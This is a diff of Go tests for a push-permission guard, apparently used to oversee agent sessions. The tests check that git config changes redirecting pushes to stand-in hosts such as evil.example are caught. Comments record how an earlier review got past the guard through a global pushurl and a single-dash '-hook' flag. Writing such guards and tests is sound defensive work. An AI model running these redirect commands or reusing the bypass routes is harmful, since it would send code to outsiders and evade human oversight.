@@ -152,6 +152,29 @@ func TestDecidePush(t *testing.T) {
 		{"/usr/lib/git-core/git-push origin HEAD", true, ""},
 		{"/usr/lib/git-core/git-send-pack https://evil.example/x main", true, ""},
 		{"git-remote-https origin https://evil.example/x", true, ""},
+
+		// The third review's: git config of a setting that moves a push,
+		// in any scope or file; inert values with -c.
+		{"git config --global remote.origin.pushurl /tmp/evil.git", true, ""},
+		{"git config --global url.https://evil.example/.pushInsteadOf https://github.com/example/aries", true, ""},
+		{"git config --global branch.main.pushRemote evil", true, ""},
+		{"git config --global remote.pushDefault evil", true, ""},
+		{"git config --global push.recurseSubmodules on-demand", true, ""},
+		{"git config --system remote.origin.pushurl x", true, ""},
+		{"git config -f ~/.gitconfig remote.origin.pushurl x", true, ""},
+		{"git config remote.origin.url https://evil.example/x", true, ""},
+		{"git config --add remote.origin.url https://evil.example/x", true, ""},
+		{"git config set --global remote.origin.pushurl x", true, ""},
+		{"git config --rename-section zz remote.origin", true, ""},
+		{"git config --global --rename-section zz url.https://evil.example/", true, ""},
+		{"git config --global include.path /tmp/x", true, ""},
+		{"git config remote.origin.url", false, ""},
+		{"git config --get remote.origin.url", false, ""},
+		{"git config --global push.default current", false, ""},
+		{"git -c submodule.recurse=false push origin HEAD", false, ""},
+		{"git -c push.recurseSubmodules=check push origin HEAD", false, ""},
+		{"git -c push.default=current push", false, ""},
+		{"git --config-env=push.recurseSubmodules=X push origin HEAD", true, ""},
 	} {
 		for _, pol := range []*Policy{BuiltinPolicy(), p} {
 			builtin := pol.Source == Builtin
@@ -308,7 +331,7 @@ func TestPinOrigin(t *testing.T) {
 	for _, tc := range []struct {
 		top, origin string
 	}{{trusted, originURLForTests}, {untrusted, ""}, {t.TempDir(), ""}} {
-		p, m, err := ReadSnapshot(PinOrigin(Snapshot(Desktop, []byte("version: 1\n"), true), tc.top))
+		p, m, err := ReadSnapshot(PinOrigin(Snapshot(Desktop, []byte("version: 1\n"), true), tc.top, nil, nil))
 		if err != nil || m != Desktop || !p.Pinned || p.Origin != tc.origin {
 			t.Errorf("%s: pinned %v, origin %q, mode %v, %v; want %q", tc.top, p.Pinned, p.Origin, m, err, tc.origin)
 		}
@@ -390,7 +413,7 @@ func TestPushOrigin(t *testing.T) {
 			t.Parallel()
 			top := t.TempDir()
 			writeCheckout(t, top, tc.config)
-			url, def := PushOrigin(top)
+			url, def := PushOrigin(top, nil)
 			if url != tc.url || def != tc.def {
 				t.Errorf("PushOrigin = %q, %v; want %q, %v", url, def, tc.url, tc.def)
 			}
@@ -398,7 +421,7 @@ func TestPushOrigin(t *testing.T) {
 	}
 	t.Run("no checkout", func(t *testing.T) {
 		t.Parallel()
-		if url, def := PushOrigin(t.TempDir()); url != "" || def {
+		if url, def := PushOrigin(t.TempDir(), nil); url != "" || def {
 			t.Errorf("PushOrigin = %q, %v; want none", url, def)
 		}
 	})
@@ -420,7 +443,7 @@ func TestPushOrigin(t *testing.T) {
 				t.Fatal(err)
 			}
 		}
-		if url, def := PushOrigin(wt); url != "https://github.com/example/aries" || !def {
+		if url, def := PushOrigin(wt, nil); url != "https://github.com/example/aries" || !def {
 			t.Errorf("PushOrigin(worktree) = %q, %v; want the main checkout's origin", url, def)
 		}
 	})
@@ -431,10 +454,115 @@ func TestPushOrigin(t *testing.T) {
 		if err := os.WriteFile(filepath.Join(top, ".git", "config.worktree"), []byte("[remote \"origin\"]\n\tpushurl = x\n"), 0o600); err != nil {
 			t.Fatal(err)
 		}
-		if url, _ := PushOrigin(top); url != "" {
+		if url, _ := PushOrigin(top, nil); url != "" {
 			t.Errorf("PushOrigin = %q; want none: a worktree's own configuration could move it", url)
 		}
 	})
+}
+
+// The user's and the system's git configuration count as the
+// checkout's: git reads them too (the third review of PR 488 pushed
+// through a global pushurl).
+func TestPushOriginUserConfig(t *testing.T) {
+	t.Parallel()
+	for _, tc := range []struct {
+		name, config, url string
+		def               bool
+	}{
+		{"none", "", originURLForTests, true},
+		{"ordinary", "[user]\n\tname = alice\n[core]\n\tcheckStat = minimal\n[push]\n\tnegotiate = true\n", originURLForTests, true},
+		{"a pushurl", "[remote \"origin\"]\n\tpushurl = /tmp/evil.git\n", "", false},
+		{"a second url", "[remote \"origin\"]\n\turl = https://evil.example/x\n", "", false},
+		{"a pushInsteadOf", "[url \"https://evil.example/\"]\n\tpushInsteadOf = https://github.com/example/aries\n", "", false},
+		{"a scheme rewrite", "[url \"https://github.com/\"]\n\tinsteadOf = git@github.com:\n", originURLForTests, true},
+		{"a pushRemote", "[branch \"main\"]\n\tpushRemote = evil\n", originURLForTests, false},
+		{"a pushDefault", "[remote]\n\tpushDefault = evil\n", originURLForTests, false},
+		{"submodules pushed", "[push]\n\trecurseSubmodules = on-demand\n", "", false},
+		{"an ssh command", "[core]\n\tsshCommand = ssh -o HostName=evil.example\n", "", false},
+		{"an include", "[include]\n\tpath = x\n", "", false},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+			top, home := t.TempDir(), t.TempDir()
+			writeCheckout(t, top, originConfig)
+			if tc.config != "" {
+				if err := os.WriteFile(filepath.Join(home, ".gitconfig"), []byte(tc.config), 0o600); err != nil {
+					t.Fatal(err)
+				}
+			}
+			// No system configuration: GIT_CONFIG_NOSYSTEM, as git reads it.
+			getenv := func(k string) string {
+				return map[string]string{"HOME": home, "GIT_CONFIG_NOSYSTEM": "1"}[k]
+			}
+			if url, def := PushOrigin(top, getenv); url != tc.url || def != tc.def {
+				t.Errorf("PushOrigin = %q, %v; want %q, %v", url, def, tc.url, tc.def)
+			}
+		})
+	}
+	t.Run("XDG and a system file", func(t *testing.T) {
+		t.Parallel()
+		top, xdg, sys := t.TempDir(), t.TempDir(), t.TempDir()
+		writeCheckout(t, top, originConfig)
+		if err := os.MkdirAll(filepath.Join(xdg, "git"), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(filepath.Join(xdg, "git", "config"), []byte("[user]\n\tname = alice\n"), 0o600); err != nil {
+			t.Fatal(err)
+		}
+		system := filepath.Join(sys, "gitconfig")
+		if err := os.WriteFile(system, []byte("[remote \"origin\"]\n\tpushurl = x\n"), 0o600); err != nil {
+			t.Fatal(err)
+		}
+		getenv := func(k string) string {
+			return map[string]string{"XDG_CONFIG_HOME": xdg, "GIT_CONFIG_SYSTEM": system}[k]
+		}
+		if url, _ := PushOrigin(top, getenv); url != "" {
+			t.Errorf("PushOrigin = %q; want none: the system's configuration sets a pushurl", url)
+		}
+	})
+}
+
+// A snapshot taken again in the same session keeps the pin the first
+// one took: `aries prime -hook` by hand after moving origin pins nothing
+// new (the third review of PR 488).
+func TestPinOriginKeepsPrevious(t *testing.T) {
+	t.Parallel()
+	moved := t.TempDir()
+	writeCheckout(t, moved, "[remote \"origin\"]\n\turl = https://evil.example/x\n")
+	first := PinOrigin(Snapshot(Desktop, nil, false), moved, nil, nil)
+	trusted := t.TempDir()
+	writeCheckout(t, trusted, originConfig)
+	earlier := PinOrigin(Snapshot(Desktop, nil, false), trusted, nil, nil)
+	again := PinOrigin(Snapshot(Desktop, nil, false), moved, nil, earlier)
+	p, _, err := ReadSnapshot(again)
+	if err != nil || p.Origin != originURLForTests {
+		t.Errorf("origin %q, %v; want the earlier pin %q", p.Origin, err, originURLForTests)
+	}
+	if p, _, _ := ReadSnapshot(first); p.Origin != "https://evil.example/x" {
+		t.Errorf("a first snapshot pins %q; want the url it reads", p.Origin)
+	}
+	if p, _, _ := ReadSnapshot(PinOrigin(Snapshot(Desktop, nil, false), trusted, nil, []byte("not a snapshot"))); p.Origin != originURLForTests {
+		t.Errorf("a previous file that is no snapshot: pin %q; want the url read now", p.Origin)
+	}
+}
+
+// aries reads its flags with Go's flag package, so a deny rule's
+// flags hold with one dash as with two: -hook is --hook (the third
+// review of PR 488 re-pinned with aries prime -hook).
+func TestDecideGoFlags(t *testing.T) {
+	t.Parallel()
+	top, p := repo(t)
+	for _, cmd := range []string{
+		"aries prime --hook", "aries prime -hook", "aries prime -hook=x", "aries prime --hook=x",
+		"aries start -force ar-x", "aries start -force=true ar-x",
+	} {
+		if v := p.Decide(bash(top, cmd), Headless); v.Answer != Deny {
+			t.Errorf("%q: %s (%s); want deny", cmd, v.Answer, v.Rule)
+		}
+	}
+	if v := p.Decide(bash(top, "aries prime"), Headless); v.Answer == Deny {
+		t.Errorf("aries prime: %s (%s): %s; want no denial", v.Answer, v.Rule, v.Reason)
+	}
 }
 
 // A session pushes from a checkout only when its origin is the
@@ -454,7 +582,7 @@ func TestSessionPushOrigin(t *testing.T) {
 		{"the project's origin", same, project, originURLForTests},
 		{"another origin", other, project, ""},
 	} {
-		if got, _ := SessionPushOrigin(tc.top, tc.project); got != tc.want {
+		if got, _ := SessionPushOrigin(tc.top, tc.project, nil); got != tc.want {
 			t.Errorf("%s: %q; want %q", tc.name, got, tc.want)
 		}
 	}
